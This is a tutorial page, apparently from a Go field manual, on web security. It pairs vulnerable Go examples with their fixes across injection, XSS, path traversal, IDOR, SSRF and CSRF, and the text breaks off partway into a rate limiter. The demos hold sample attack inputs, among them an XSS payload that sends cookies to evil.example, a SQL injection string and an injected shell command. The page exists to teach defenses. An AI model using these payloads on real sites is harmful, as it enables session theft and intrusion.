@@ -1,0 +1,796 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Web Security Essentials · Go Field Manual</title>
+<link rel="stylesheet" href="../assets/css/guide.css">
+<script>try{var t=localStorage.getItem("goguide:theme");document.documentElement.dataset.theme=(t==="dark"||t==="light")?t:(matchMedia("(prefers-color-scheme: dark)").matches?"dark":"light")}catch(e){}</script>
+<script defer src="../assets/js/nav-data.js"></script>
+<script defer src="../assets/js/search-index.js"></script>
+<script defer src="../assets/js/highlight.js"></script>
+<script defer src="../assets/js/stepper.js"></script>
+<script defer src="../assets/js/search.js"></script>
+<script defer src="../assets/js/anim/owasp-attack.js"></script>
+<script defer src="../assets/js/core.js"></script>
+</head>
+<body data-slug="44-web-security">
+<main class="topic">
+<header>
+  <p class="kicker">Part 7, topic 44</p>
+  <h1>Web Security Essentials</h1>
+  <p class="lede">Backend engineers are expected to write code that stands up to the common attacks: injection, XSS, CSRF, SSRF, path traversal and broken access control. Go's standard library makes the safe way easy (placeholders, <code>html/template</code>, <code>os.Root</code>, <code>crypto/rand</code>), but only if you know which way is the safe one. Every unsafe example on this page sits next to its fix.</p>
+</header>
+
+<section id="concept">
+  <h2>Concept</h2>
+  <h3>The OWASP Top 10, from a Go backend's point of view</h3>
+  <p>OWASP is a security group that publishes a list of the most common web risks. The categories below follow the 2021 edition. Newer editions reorder and merge some categories, so check owasp.org for the current list. The attacks and defenses stay the same.</p>
+  <table>
+    <tr><th>Risk</th><th>What it looks like</th><th>Go defense</th></tr>
+    <tr><td><strong>Broken access control</strong> (#1)</td><td>IDOR (insecure direct object reference): <code>/orders/1002</code> returns someone else's order. Missing role checks.</td><td>Check permission for every object: <code>WHERE id=$1 AND owner_id=$2</code>. Deny unless allowed. Role-checking middleware (Topic 38).</td></tr>
+    <tr><td><strong>Cryptographic failures</strong></td><td>Passwords stored as plain text, weak hashes, plain HTTP, guessable tokens</td><td>bcrypt or argon2id (Topic 38), TLS, <code>crypto/rand</code>; never <code>math/rand</code> for secrets</td></tr>
+    <tr><td><strong>Injection</strong></td><td>SQL built with <code>+</code>, <code>sh -c</code> with user input</td><td>Placeholders (<code>$1</code>), <code>exec.Command(name, args...)</code> without a shell, allow-lists</td></tr>
+    <tr><td><strong>Insecure design</strong></td><td>No rate limits on login, unlimited password resets</td><td>Rate limiting (Topic 36), thinking through how attackers could abuse each feature</td></tr>
+    <tr><td><strong>Security misconfiguration</strong></td><td>Debug endpoints open, <code>pprof</code> public, loose CORS, detailed errors</td><td>Admin ports kept internal, strict CORS, plain error messages</td></tr>
+    <tr><td><strong>Vulnerable components</strong></td><td>Old dependencies with known security holes (CVEs)</td><td><code>govulncheck ./...</code> in CI, which reports only holes your code actually reaches</td></tr>
+    <tr><td><strong>Authentication failures</strong></td><td>Credential stuffing (trying leaked passwords), sessions that never expire</td><td>Rate limits, MFA, short-lived tokens, replacing and revoking them (Topic 38)</td></tr>
+    <tr><td><strong>Integrity failures</strong></td><td>Unsigned webhooks, decoding untrusted data into objects</td><td>Check HMAC signatures with <code>hmac.Equal</code>, <code>go.sum</code> checksums</td></tr>
+    <tr><td><strong>Logging failures</strong></td><td>No record of who did what, or passwords and tokens in logs</td><td>Structured logs of security events, hiding secrets with <code>slog.LogValuer</code> (Topic 39)</td></tr>
+    <tr><td><strong>SSRF</strong> (server-side request forgery)</td><td>"Fetch this URL" reaching <code>169.254.169.254</code> or internal services</td><td>Check the real IP address in <code>net.Dialer.Control</code>, and allow-list destinations</td></tr>
+  </table>
+
+  <h3>Defenses for browser-facing apps</h3>
+  <ul>
+    <li><strong>XSS</strong> (cross-site scripting: an attacker's script running in your page): build HTML with <code>html/template</code>, which escapes values based on where they appear, and add a Content-Security-Policy as a second layer. JSON APIs should set <code>Content-Type: application/json</code> and <code>X-Content-Type-Options: nosniff</code>.</li>
+    <li><strong>CSRF</strong> (cross-site request forgery): another site can trick a browser into sending requests that change data, using your user's cookies. Use <code>SameSite=Lax</code> or <code>Strict</code> cookies, plus <code>http.CrossOriginProtection</code> (Go 1.25), which rejects data-changing requests from other sites using the <code>Sec-Fetch-Site</code> and <code>Origin</code> headers. APIs that use a bearer token in a header aren't open to this in the same way, because browsers don't add that header by themselves.</li>
+    <li><strong>Cookies:</strong> <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code>, a narrow <code>Path</code>, short lifetimes.</li>
+    <li><strong>Headers:</strong> <code>Strict-Transport-Security</code>, <code>Content-Security-Policy</code>, <code>X-Content-Type-Options</code>, <code>Referrer-Policy</code>, and <code>frame-ancestors</code> against clickjacking (your page hidden inside another site's frame).</li>
+  </ul>
+  <aside class="hook"><p>CSRF is a stranger handing your customer a pre-filled order form and asking them to sign it. The browser signs it automatically by attaching the shop's cookie. The fix is to check where the form came from: <code>Sec-Fetch-Site: cross-site</code> means it came from another site, so the shop refuses it.</p><p><b>Remember:</b> Refuse cross-site writes; cookies are SameSite and HttpOnly.</p></aside>
+
+  <h3>Server hygiene</h3>
+  <ul>
+    <li>Limit everything: request bodies (<code>http.MaxBytesReader</code>), header sizes, timeouts (Topic 34), rate limits, page sizes.</li>
+    <li><strong>TLS:</strong> Go's defaults are good (TLS 1.2+, modern ciphers). Never set <code>InsecureSkipVerify: true</code> outside tests.</li>
+    <li><strong>Secrets</strong> come from the environment or a secret manager, never the repository. Change them regularly, and never log them.</li>
+    <li><strong>Errors:</strong> log the details on the server, and send clients a plain message (no stack traces or SQL errors).</li>
+    <li>Compare secrets with <code>crypto/subtle.ConstantTimeCompare</code> or <code>hmac.Equal</code>, so timing doesn't leak them.</li>
+  </ul>
+  <aside class="hook"><p>A rate limit is a bouncer with a clicker. Each IP address gets five tries at the login door a minute. A forgetful customer never notices; a password-guessing robot gets nowhere.</p><p><b>Remember:</b> Limit sizes, times and attempts. Every limit is a defense.</p></aside>
+
+  <aside class="js-note"><b>In JS →</b> Express apps reach for <code>helmet</code>, <code>csurf</code>, DOMPurify and an ORM's escaping. In Go, most of it is in the standard library: <code>html/template</code> escapes by default, <code>database/sql</code> and pgx use placeholders, <code>http.CrossOriginProtection</code> handles CSRF, and <code>os.Root</code> keeps file access inside one folder. The attacks are the same: React's JSX escaping does the job <code>html/template</code> does in Go.</aside>
+</section>
+
+<section id="animation">
+  <h2>Animation: the same input, unsafe and safe</h2>
+  <div class="anim" data-anim="owasp-attack" aria-label="Animation of a SQL injection payload against concatenated SQL and a parameterized query, then an XSS payload against text/template and html/template"></div>
+</section>
+
+<section id="use-case">
+  <h2>Real-world use case</h2>
+  <div class="usecase">
+    <h3>Fixing the findings from a security review</h3>
+    <p>Before a big customer signed, their security team reviewed a marketplace API. The report listed:</p>
+    <ul>
+      <li><strong>High, IDOR:</strong> <code>GET /invoices/{id}</code> returned any invoice to any logged-in user. Fixed by limiting every query to the user's own company and account, with a test per endpoint that "user A can't read user B's object".</li>
+      <li><strong>High, SSRF:</strong> the webhook-URL feature could reach the cloud's metadata endpoint. Fixed with a dialer that blocks private and link-local IP addresses after the DNS lookup, and no redirects to blocked hosts.</li>
+      <li><strong>Medium, path traversal:</strong> invoice downloads added <code>?file=</code> onto a folder path. Fixed with <code>os.Root</code>, and with random IDs instead of filenames.</li>
+      <li><strong>Medium:</strong> no CSRF protection on the cookie-based admin panel, and missing security headers. Fixed with middleware: <code>CrossOriginProtection</code>, CSP, HSTS.</li>
+      <li><strong>Low:</strong> password-reset tokens from <code>math/rand</code>, and an API-key check with <code>==</code>. Fixed with <code>crypto/rand.Text()</code> and <code>subtle.ConstantTimeCompare</code>.</li>
+      <li><code>govulncheck</code> was added to CI. It found one reachable hole in an old dependency, which was upgraded. The retest was clean.</li>
+    </ul>
+  </div>
+</section>
+
+<section id="code">
+  <h2>Code</h2>
+  <h3>SQL injection (from Topic 37, run against real Postgres)</h3>
+  <figure class="code"><pre><code class="language-go">input := "nobody@example.com' OR '1'='1" // typed into a login or search box
+
+// VULNERABLE: user input concatenated into SQL.
+unsafe := "SELECT email, role FROM users WHERE email = '" + input + "'"
+
+// FIX: a placeholder sends the value separately from the SQL text.
+rows, err := pool.Query(ctx, "SELECT email, role FROM users WHERE email = $1", input)</code></pre></figure>
+  <figure class="code"><pre><code class="language-sh">$ go run ./37-databases/injection    # output from a real run against postgres:17-alpine in Docker
+concatenated: 2 rows (every user leaked)
+placeholder:  0 rows</code></pre></figure>
+  <p>Placeholders can't be used for names in the SQL itself (table or column names, the <code>ORDER BY</code> direction). For those, map the user's choice through an allow-list: <code>map[string]string{"newest": "created_at DESC"}</code>.</p>
+
+  <h3>XSS: text/template vs html/template</h3>
+  <figure class="code" data-src="44-web-security/xss/main.go"><pre><code class="language-go">// XSS: text/template (or string building) writes user input verbatim;
+// html/template escapes it for the context it appears in: HTML text,
+// attributes, URLs and JavaScript each get different escaping.
+package main
+
+import (
+	htmltemplate &#34;html/template&#34;
+	&#34;os&#34;
+	texttemplate &#34;text/template&#34;
+)
+
+const page = `&lt;p&gt;Review by {{.Name}}&lt;/p&gt;
+&lt;a href=&#34;{{.Website}}&#34;&gt;website&lt;/a&gt;
+&lt;script&gt;var author = &#34;{{.Name}}&#34;;&lt;/script&gt;
+`
+
+type Review struct{ Name, Website string }
+
+func main() {
+	evil := Review{
+		Name:    `&lt;img src=x onerror=&#34;fetch(&#39;//evil.example/steal?c=&#39;+document.cookie)&#34;&gt;`,
+		Website: `javascript:alert(1)`,
+	}
+
+	os.Stdout.WriteString(&#34;--- text/template // VULNERABLE: renders attacker HTML and script\n&#34;)
+	// VULNERABLE: text/template does no escaping; never use it for HTML.
+	t := texttemplate.Must(texttemplate.New(&#34;p&#34;).Parse(page))
+	t.Execute(os.Stdout, evil)
+
+	os.Stdout.WriteString(&#34;--- html/template (contextual auto-escaping)\n&#34;)
+	h := htmltemplate.Must(htmltemplate.New(&#34;p&#34;).Parse(page))
+	h.Execute(os.Stdout, evil)
+}
+</code></pre><pre class="output" data-run="44-web-security/xss">--- text/template // VULNERABLE: renders attacker HTML and script
+&lt;p&gt;Review by &lt;img src=x onerror=&#34;fetch(&#39;//evil.example/steal?c=&#39;+document.cookie)&#34;&gt;&lt;/p&gt;
+&lt;a href=&#34;javascript:alert(1)&#34;&gt;website&lt;/a&gt;
+&lt;script&gt;var author = &#34;&lt;img src=x onerror=&#34;fetch(&#39;//evil.example/steal?c=&#39;+document.cookie)&#34;&gt;&#34;;&lt;/script&gt;
+--- html/template (contextual auto-escaping)
+&lt;p&gt;Review by &amp;lt;img src=x onerror=&amp;#34;fetch(&amp;#39;//evil.example/steal?c=&amp;#39;&amp;#43;document.cookie)&amp;#34;&amp;gt;&lt;/p&gt;
+&lt;a href=&#34;#ZgotmplZ&#34;&gt;website&lt;/a&gt;
+&lt;script&gt;var author = &#34;\u003cimg src=x onerror=\u0022fetch(\u0027\/\/evil.example\/steal?c=\u0027\u002bdocument.cookie)\u0022\u003e&#34;;&lt;/script&gt;</pre></figure>
+  <p>Notice the three different kinds of escaping: HTML entities in text, <code>#ZgotmplZ</code> replacing a dangerous <code>javascript:</code> URL, and <code>\u003c</code> inside the script. Don't switch it off with <code>template.HTML(userInput)</code>.</p>
+
+  <h3>Command injection</h3>
+  <figure class="code" data-src="44-web-security/cmdinject/main.go"><pre><code class="language-go">// Command injection: never build a shell command line from user input.
+// exec.Command with separate arguments runs the program directly, with no
+// shell to interpret ; | $( ) and friends.
+package main
+
+import (
+	&#34;fmt&#34;
+	&#34;os/exec&#34;
+	&#34;regexp&#34;
+)
+
+var validName = regexp.MustCompile(`^[a-zA-Z0-9_-]{1,64}\.txt$`)
+
+func main() {
+	filename := `report.txt; echo PWNED`
+
+	// VULNERABLE: the shell parses the whole string, so &#34;; echo PWNED&#34; runs too.
+	out, _ := exec.Command(&#34;sh&#34;, &#34;-c&#34;, &#34;echo processing &#34;+filename).CombinedOutput()
+	fmt.Printf(&#34;via sh -c:     %s&#34;, out)
+
+	// Fix 1: no shell. The whole input is one argument, a plain string.
+	out, _ = exec.Command(&#34;echo&#34;, &#34;processing&#34;, filename).CombinedOutput()
+	fmt.Printf(&#34;argument list: %s&#34;, out)
+
+	// Fix 2: validate against an allowlist before using input at all.
+	fmt.Println(&#34;allowlist ok?&#34;, validName.MatchString(filename), validName.MatchString(&#34;report.txt&#34;))
+}
+</code></pre><pre class="output" data-run="44-web-security/cmdinject">via sh -c:     processing report.txt
+PWNED
+argument list: processing report.txt; echo PWNED
+allowlist ok? false true</pre></figure>
+
+  <h3>Path traversal and os.Root</h3>
+  <figure class="code" data-src="44-web-security/traversal/main.go"><pre><code class="language-go">// Path traversal: &#34;../../etc/passwd&#34; in a filename parameter. os.Root
+// (Go 1.24) confines every file operation to one directory, including
+// through symlinks, so &#34;..&#34; can&#39;t escape it.
+package main
+
+import (
+	&#34;fmt&#34;
+	&#34;os&#34;
+	&#34;path/filepath&#34;
+)
+
+func main() {
+	base, _ := os.MkdirTemp(&#34;&#34;, &#34;uploads&#34;)
+	defer os.RemoveAll(base)
+	os.WriteFile(filepath.Join(base, &#34;invoice-17.pdf&#34;), []byte(&#34;%PDF invoice&#34;), 0o600)
+	secret := filepath.Join(filepath.Dir(base), &#34;guide-secret.txt&#34;)
+	os.WriteFile(secret, []byte(&#34;DB_PASSWORD=hunter2&#34;), 0o600)
+	defer os.Remove(secret)
+
+	requested := &#34;../guide-secret.txt&#34; // from ?file=…
+
+	// VULNERABLE: filepath.Join cleans the path but happily walks out of base.
+	data, err := os.ReadFile(filepath.Join(base, requested))
+	fmt.Printf(&#34;filepath.Join: %q err=%v\n&#34;, data, err)
+
+	// Fix: open files through an os.Root.
+	root, err := os.OpenRoot(base)
+	if err != nil {
+		panic(err)
+	}
+	defer root.Close()
+	if _, err := root.Open(requested); err != nil {
+		fmt.Println(&#34;os.Root:       blocked:&#34;, err)
+	}
+	f, err := root.Open(&#34;invoice-17.pdf&#34;)
+	if err == nil {
+		buf := make([]byte, 12)
+		n, _ := f.Read(buf)
+		f.Close()
+		fmt.Printf(&#34;os.Root:       allowed: %q\n&#34;, buf[:n])
+	}
+	fmt.Println(&#34;filepath.IsLocal(requested):&#34;, filepath.IsLocal(requested))
+}
+</code></pre><pre class="output" data-run="44-web-security/traversal">filepath.Join: &#34;DB_PASSWORD=hunter2&#34; err=&lt;nil&gt;
+os.Root:       blocked: openat ../guide-secret.txt: path escapes from parent
+os.Root:       allowed: &#34;%PDF invoice&#34;
+filepath.IsLocal(requested): false</pre></figure>
+
+  <h3>Broken access control (IDOR)</h3>
+  <figure class="code" data-src="44-web-security/idor/main.go"><pre><code class="language-go">// Broken access control (IDOR): authentication says WHO you are; every
+// handler must still check that this user may access THIS object.
+package main
+
+import (
+	&#34;fmt&#34;
+	&#34;net/http&#34;
+	&#34;net/http/httptest&#34;
+	&#34;strings&#34;
+)
+
+type Order struct{ ID, OwnerID, Total string }
+
+var orders = map[string]Order{
+	&#34;1001&#34;: {&#34;1001&#34;, &#34;alice&#34;, &#34;₹1499&#34;},
+	&#34;1002&#34;: {&#34;1002&#34;, &#34;bob&#34;, &#34;₹249&#34;},
+}
+
+// userFrom stands in for real auth middleware (Topic 38).
+func userFrom(r *http.Request) string { return r.Header.Get(&#34;X-Demo-User&#34;) }
+
+// VULNERABLE: any logged-in user can read any order by changing the ID.
+func getOrderVulnerable(w http.ResponseWriter, r *http.Request) {
+	o, ok := orders[r.PathValue(&#34;id&#34;)]
+	if !ok {
+		http.NotFound(w, r)
+		return
+	}
+	fmt.Fprintf(w, &#34;order %s total %s&#34;, o.ID, o.Total)
+}
+
+// Fix: scope the lookup to the caller. Return 404, not 403, so attackers
+// can&#39;t learn which IDs exist. In SQL: WHERE id = $1 AND owner_id = $2.
+func getOrder(w http.ResponseWriter, r *http.Request) {
+	o, ok := orders[r.PathValue(&#34;id&#34;)]
+	if !ok || o.OwnerID != userFrom(r) {
+		http.NotFound(w, r)
+		return
+	}
+	fmt.Fprintf(w, &#34;order %s total %s&#34;, o.ID, o.Total)
+}
+
+func main() {
+	mux := http.NewServeMux()
+	mux.HandleFunc(&#34;GET /v1/orders/{id}&#34;, getOrderVulnerable)
+	mux.HandleFunc(&#34;GET /v2/orders/{id}&#34;, getOrder)
+	for _, path := range []string{&#34;/v1/orders/1001&#34;, &#34;/v1/orders/1002&#34;, &#34;/v2/orders/1001&#34;, &#34;/v2/orders/1002&#34;} {
+		req := httptest.NewRequest(&#34;GET&#34;, path, nil)
+		req.Header.Set(&#34;X-Demo-User&#34;, &#34;alice&#34;)
+		rec := httptest.NewRecorder()
+		mux.ServeHTTP(rec, req)
+		fmt.Printf(&#34;alice GET %s → %d %s\n&#34;, path, rec.Code, strings.TrimSpace(rec.Body.String()))
+	}
+}
+</code></pre><pre class="output" data-run="44-web-security/idor">alice GET /v1/orders/1001 → 200 order 1001 total ₹1499
+alice GET /v1/orders/1002 → 200 order 1002 total ₹249
+alice GET /v2/orders/1001 → 200 order 1001 total ₹1499
+alice GET /v2/orders/1002 → 404 404 page not found</pre></figure>
+
+  <h3>SSRF: check the IP you actually connect to</h3>
+  <figure class="code" data-src="44-web-security/ssrf/main.go"><pre><code class="language-go">// SSRF: a &#34;fetch this URL for me&#34; feature (webhooks, link previews, image
+// imports) can be aimed at internal addresses like the cloud metadata
+// service. Check the IP actually being dialed, after DNS resolution, so
+// DNS tricks and redirects can&#39;t bypass it.
+package main
+
+import (
+	&#34;context&#34;
+	&#34;errors&#34;
+	&#34;fmt&#34;
+	&#34;net&#34;
+	&#34;net/http&#34;
+	&#34;net/netip&#34;
+	&#34;syscall&#34;
+	&#34;time&#34;
+)
+
+var errBlocked = errors.New(&#34;destination not allowed&#34;)
+
+func allowed(ip netip.Addr) bool {
+	ip = ip.Unmap()
+	return ip.IsGlobalUnicast() &amp;&amp; !ip.IsPrivate() &amp;&amp; !ip.IsLoopback() &amp;&amp; !ip.IsLinkLocalUnicast()
+}
+
+// safeClient refuses to connect to private, loopback and link-local IPs.
+func safeClient() *http.Client {
+	dialer := &amp;net.Dialer{
+		Timeout: 5 * time.Second,
+		Control: func(network, address string, _ syscall.RawConn) error {
+			ap, err := netip.ParseAddrPort(address)
+			if err != nil || !allowed(ap.Addr()) {
+				return fmt.Errorf(&#34;%w: %s&#34;, errBlocked, address)
+			}
+			return nil
+		},
+	}
+	return &amp;http.Client{
+		Timeout:   10 * time.Second,
+		Transport: &amp;http.Transport{DialContext: dialer.DialContext},
+	}
+}
+
+func main() {
+	for _, s := range []string{&#34;169.254.169.254&#34;, &#34;10.0.0.5&#34;, &#34;127.0.0.1&#34;, &#34;::1&#34;, &#34;192.168.1.1&#34;, &#34;93.184.215.14&#34;} {
+		fmt.Printf(&#34;%-16s allowed=%v\n&#34;, s, allowed(netip.MustParseAddr(s)))
+	}
+
+	// The cloud metadata endpoint: the classic SSRF target for stealing credentials.
+	req, _ := http.NewRequestWithContext(context.Background(), &#34;GET&#34;, &#34;http://169.254.169.254/latest/meta-data/&#34;, nil)
+	_, err := safeClient().Do(req)
+	fmt.Println(&#34;fetch metadata:&#34;, errors.Is(err, errBlocked), &#34;→&#34;, err)
+}
+</code></pre><pre class="output" data-run="44-web-security/ssrf">169.254.169.254  allowed=false
+10.0.0.5         allowed=false
+127.0.0.1        allowed=false
+::1              allowed=false
+192.168.1.1      allowed=false
+93.184.215.14    allowed=true
+fetch metadata: true → Get &#34;http://169.254.169.254/latest/meta-data/&#34;: dial tcp 169.254.169.254:80: destination not allowed: 169.254.169.254:80</pre></figure>
+  <p>The check runs in <code>Dialer.Control</code>: after the DNS lookup, on every connection (redirects included). Checking the hostname text before the request can be tricked with a DNS name that points to <code>127.0.0.1</code>. The demo never connects anywhere: the connection is refused before any packet is sent.</p>
+
+  <h3>Randomness, signatures and constant-time comparison</h3>
+  <figure class="code" data-src="44-web-security/secrets/main.go"><pre><code class="language-go">// Tokens, randomness and comparisons. math/rand is predictable; tokens
+// must come from crypto/rand. Comparing secrets with == leaks timing;
+// use crypto/subtle.
+package main
+
+import (
+	&#34;crypto/hmac&#34;
+	&#34;crypto/rand&#34;
+	&#34;crypto/sha256&#34;
+	&#34;crypto/subtle&#34;
+	&#34;encoding/hex&#34;
+	&#34;fmt&#34;
+	mrand &#34;math/rand/v2&#34;
+)
+
+func main() {
+	// VULNERABLE: a seeded math/rand generator is fully predictable.
+	a := mrand.New(mrand.NewPCG(42, 0))
+	b := mrand.New(mrand.NewPCG(42, 0)) // an attacker who guesses the seed
+	fmt.Println(&#34;math/rand tokens equal?&#34;, a.Uint64() == b.Uint64())
+
+	// Fix: crypto/rand. rand.Text (Go 1.24) gives a 26-char base32 token.
+	tok := rand.Text()
+	fmt.Println(&#34;crypto/rand token length:&#34;, len(tok))
+
+	// Webhook signature check: HMAC-SHA256 of the body with a shared secret.
+	secret := []byte(&#34;whsec_demo&#34;)
+	body := []byte(`{&#34;event&#34;:&#34;payment.succeeded&#34;,&#34;order&#34;:&#34;A1&#34;}`)
+	mac := hmac.New(sha256.New, secret)
+	mac.Write(body)
+	expected := mac.Sum(nil)
+	got, _ := hex.DecodeString(hex.EncodeToString(expected)) // header value from the sender
+
+	// VULNERABLE: string(got) == string(expected) can return early on the first
+	// differing byte, and that timing difference is measurable.
+	fmt.Println(&#34;hmac.Equal:&#34;, hmac.Equal(got, expected))
+	got[0] ^= 1
+	fmt.Println(&#34;tampered:  &#34;, hmac.Equal(got, expected))
+	fmt.Println(&#34;subtle.ConstantTimeCompare(api keys):&#34;, subtle.ConstantTimeCompare([]byte(&#34;key-123&#34;), []byte(&#34;key-124&#34;)))
+}
+</code></pre><pre class="output" data-run="44-web-security/secrets">math/rand tokens equal? true
+crypto/rand token length: 26
+hmac.Equal: true
+tampered:   false
+subtle.ConstantTimeCompare(api keys): 0</pre></figure>
+
+  <h3>Headers, CSRF protection, cookies and body limits</h3>
+  <figure class="code" data-src="44-web-security/headers/main.go"><pre><code class="language-go">// Defense-in-depth middleware: security headers, cross-origin (CSRF)
+// protection with http.CrossOriginProtection (Go 1.25), a body-size limit,
+// and safe cookie attributes.
+package main
+
+import (
+	&#34;fmt&#34;
+	&#34;net/http&#34;
+	&#34;net/http/httptest&#34;
+	&#34;sort&#34;
+)
+
+func securityHeaders(next http.Handler) http.Handler {
+	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		h := w.Header()
+		h.Set(&#34;Content-Security-Policy&#34;, &#34;default-src &#39;self&#39;; frame-ancestors &#39;none&#39;&#34;)
+		h.Set(&#34;Strict-Transport-Security&#34;, &#34;max-age=63072000; includeSubDomains&#34;)
+		h.Set(&#34;X-Content-Type-Options&#34;, &#34;nosniff&#34;)
+		h.Set(&#34;Referrer-Policy&#34;, &#34;strict-origin-when-cross-origin&#34;)
+		r.Body = http.MaxBytesReader(w, r.Body, 1&lt;&lt;20) // 1 MiB
+		next.ServeHTTP(w, r)
+	})
+}
+
+func main() {
+	mux := http.NewServeMux()
+	mux.HandleFunc(&#34;POST /account/email&#34;, func(w http.ResponseWriter, r *http.Request) {
+		http.SetCookie(w, &amp;http.Cookie{
+			Name: &#34;session&#34;, Value: &#34;opaque-id&#34;, Path: &#34;/&#34;,
+			HttpOnly: true,                 // JavaScript can&#39;t read it (limits XSS damage)
+			Secure:   true,                 // HTTPS only
+			SameSite: http.SameSiteLaxMode, // not sent on cross-site POSTs
+		})
+		fmt.Fprint(w, &#34;email changed&#34;)
+	})
+	csrf := http.NewCrossOriginProtection()
+	h := securityHeaders(csrf.Handler(mux))
+
+	send := func(label string, mod func(*http.Request)) *httptest.ResponseRecorder {
+		req := httptest.NewRequest(&#34;POST&#34;, &#34;https://shop.example/account/email&#34;, nil)
+		mod(req)
+		rec := httptest.NewRecorder()
+		h.ServeHTTP(rec, req)
+		fmt.Printf(&#34;%-34s → %d\n&#34;, label, rec.Code)
+		return rec
+	}
+	rec := send(&#34;same-origin form POST&#34;, func(r *http.Request) { r.Header.Set(&#34;Sec-Fetch-Site&#34;, &#34;same-origin&#34;) })
+	send(&#34;POST from evil.example (CSRF)&#34;, func(r *http.Request) { r.Header.Set(&#34;Sec-Fetch-Site&#34;, &#34;cross-site&#34;) })
+
+	keys := make([]string, 0)
+	for k := range rec.Header() {
+		keys = append(keys, k)
+	}
+	sort.Strings(keys)
+	for _, k := range keys {
+		fmt.Printf(&#34;  %s: %s\n&#34;, k, rec.Header().Get(k))
+	}
+}
+</code></pre><pre class="output" data-run="44-web-security/headers">same-origin form POST              → 200
+POST from evil.example (CSRF)      → 403
+  Content-Security-Policy: default-src &#39;self&#39;; frame-ancestors &#39;none&#39;
+  Content-Type: text/plain; charset=utf-8
+  Referrer-Policy: strict-origin-when-cross-origin
+  Set-Cookie: session=opaque-id; Path=/; HttpOnly; Secure; SameSite=Lax
+  Strict-Transport-Security: max-age=63072000; includeSubDomains
+  X-Content-Type-Options: nosniff</pre></figure>
+
+  <h3>Scanning dependencies</h3>
+  <figure class="code"><pre><code class="language-sh">$ go install golang.org/x/vuln/cmd/govulncheck@latest
+$ govulncheck ./...      # reports only vulnerabilities in code paths you actually call</code></pre></figure>
+  <p>govulncheck isn't installed where this guide was built, so no real output is shown.</p>
+</section>
+
+<section id="gotchas">
+  <h2>Gotchas</h2>
+  <div class="gotcha"><strong>Escaping by hand</strong><p>Replacing <code>'</code> with <code>''</code>, or stripping out <code>&lt;script&gt;</code>, always misses a case. Use placeholders and <code>html/template</code>, which keep data and code apart by design.</p></div>
+  <div class="gotcha"><strong>Logging in without permission checks</strong><p>"The user is logged in" isn't "the user may see this order". Check ownership (or which company it belongs to) on every object, and test it.</p></div>
+  <div class="gotcha"><strong>Checking the URL text for SSRF</strong><p>Hostnames can point anywhere, redirects change the target, and IPv6 or decimal IP forms slip past regexes. Check the real IP when connecting.</p></div>
+  <div class="gotcha"><strong>Trusting <code>filepath.Join</code> or <code>Clean</code> for security</strong><p>They tidy paths; they don't keep them inside a folder. Use <code>os.Root</code>, reject inputs where <code>filepath.IsLocal</code> is false, or use random IDs.</p></div>
+  <div class="gotcha"><strong>Leaking information in errors</strong><p>Returning raw database errors or stack traces helps attackers map your system. Be consistent with 403 vs 404, too: a 403 for someone else's object confirms it exists.</p></div>
+</section>
+
+<section id="build">
+  <h2>Build the shop</h2>
+  <p>The shop already does a lot right: bcrypt, HttpOnly cookies, body limits, placeholders in SQL, no internals in error messages. This topic adds the last layer: security headers on every response, refusing cross-site form posts, a limit on login attempts, and a safety net that keeps secrets out of the logs.</p>
+  <ol class="build-files">
+    <li>Add <code>golang.org/x/time</code> for its token-bucket rate limiter. This is the shop's final <code>go.mod</code>:
+      <figure class="code"><pre><code class="language-sh">$ go get golang.org/x/time@v0.16.0</code></pre></figure>
+      <figure class="code" data-src="shop/part-07/go.mod"><pre><code class="language-text">module github.com/you/dukaan
+
+go 1.27
+
+require (
+	github.com/jackc/pgx/v5 v5.11.0
+	github.com/redis/go-redis/v9 v9.14.1
+	golang.org/x/crypto v0.58.0
+	golang.org/x/sync v0.24.0
+	golang.org/x/time v0.16.0
+)
+
+require (
+	github.com/cespare/xxhash/v2 v2.3.0 // indirect
+	github.com/dgryski/go-rendezvous v0.0.0-20200823014737-9f7001d12a5f // indirect
+	github.com/jackc/pgpassfile v1.0.0 // indirect
+	github.com/jackc/pgservicefile v0.0.0-20240606120523-5a60cdf6a761 // indirect
+	github.com/jackc/puddle/v2 v2.2.2 // indirect
+	golang.org/x/text v0.43.0 // indirect
+)
+</code></pre></figure></li>
+    <li>Add <code>httpapi/security.go</code>. A token bucket holds five tokens per IP address and refills one every 12 seconds; a refused try doesn't use a token up. Old entries are forgotten after 10 minutes so the map can't grow forever:
+      <figure class="code" data-src="shop/part-07/httpapi/security.go"><pre><code class="language-go">package httpapi
+
+import (
+	&#34;log/slog&#34;
+	&#34;math&#34;
+	&#34;net&#34;
+	&#34;net/http&#34;
+	&#34;strconv&#34;
+	&#34;strings&#34;
+	&#34;sync&#34;
+	&#34;time&#34;
+
+	&#34;golang.org/x/time/rate&#34;
+)
+
+// securityHeaders sets the headers every API response should carry.
+func securityHeaders(next http.Handler) http.Handler {
+	return http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		h := w.Header()
+		h.Set(&#34;X-Content-Type-Options&#34;, &#34;nosniff&#34;)                                     // don&#39;t guess content types: JSON stays JSON
+		h.Set(&#34;X-Frame-Options&#34;, &#34;DENY&#34;)                                               // never show the shop inside another site&#39;s frame
+		h.Set(&#34;Referrer-Policy&#34;, &#34;no-referrer&#34;)                                        // don&#39;t leak our URLs to other sites
+		h.Set(&#34;Content-Security-Policy&#34;, &#34;default-src &#39;none&#39;; frame-ancestors &#39;none&#39;&#34;) // an API serves no scripts
+		h.Set(&#34;Strict-Transport-Security&#34;, &#34;max-age=63072000; includeSubDomains&#34;)      // HTTPS only, for two years
+		h.Set(&#34;Cache-Control&#34;, &#34;no-store&#34;)                                             // orders and sessions are personal
+		next.ServeHTTP(w, r)
+	})
+}
+
+// loginLimiter allows each IP address 5 login tries a minute. That makes
+// guessing passwords far too slow, while a person who mistypes twice
+// never notices.
+type loginLimiter struct {
+	mu     sync.Mutex
+	perMin int
+	byIP   map[string]*visitor
+	lastGC time.Time
+}
+
+type visitor struct {
+	lim  *rate.Limiter
+	seen time.Time
+}
+
+func newLoginLimiter(perMinute int) *loginLimiter {
+	return &amp;loginLimiter{perMin: perMinute, byIP: map[string]*visitor{}}
+}
+
+// wait returns 0 if this try may go ahead, or how long to wait.
+func (l *loginLimiter) wait(ip string, now time.Time) time.Duration {
+	l.mu.Lock()
+	defer l.mu.Unlock()
+	if now.Sub(l.lastGC) &gt; time.Minute { // forget IPs not seen for 10 minutes
+		for k, v := range l.byIP {
